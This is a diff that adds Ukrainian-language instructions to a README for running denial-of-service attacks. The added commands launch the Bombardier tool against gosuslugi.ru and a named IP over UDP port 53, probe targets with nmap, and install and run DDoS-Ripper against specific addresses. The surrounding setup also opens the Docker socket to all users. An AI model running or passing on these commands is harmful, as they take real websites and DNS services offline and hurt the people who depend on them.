@@ -31,4 +31,43 @@ sudo chmod 666 /var/run/docker.sock
 sudo docker run hello-world
 ```
 
+# Запуск Docker-контейнера з програмою Bombardier
+
+```
+docker run -ti alpine/bombardier -c 10000 -d 300s -l https://www.gosuslugi.ru
+```
+
+або воно ж, тільки з вказаним портом і протоколом UDP
+```
+docker run -ti alpine/bombardier -c 1000 -d 60s -l 92.223.100.53:53/UDP   
+```
+
+
+# Перевірка доступності цілі
+
+**TCP** (як правило порт 80, 21, 25, 443..):
+```
+sudo nmap -sT -Pn -p 443  195.242.82.13
+```
+
+**UDP** (як правило порт 53):
+```
+sudo nmap -sU -Pn -p 53 195.242.82.13
+```
+
+# Встановлення DDoS-Ripper
+
+```
+sudo apt-get install python git
+cd ~
+git clone https://github.com/palahsu/DDoS-Ripper
+cd DDoS-Ripper
+```
+
+# Запуск DDoS-Ripper:
+```
+python3 DRipper.py -s {IP or WebSite} -p {Port} -t 135 -q 10000
+тобто
+python3 DRipper.py -s 92.223.100.53 -p 53 -t 135 -q 1000
+```
 
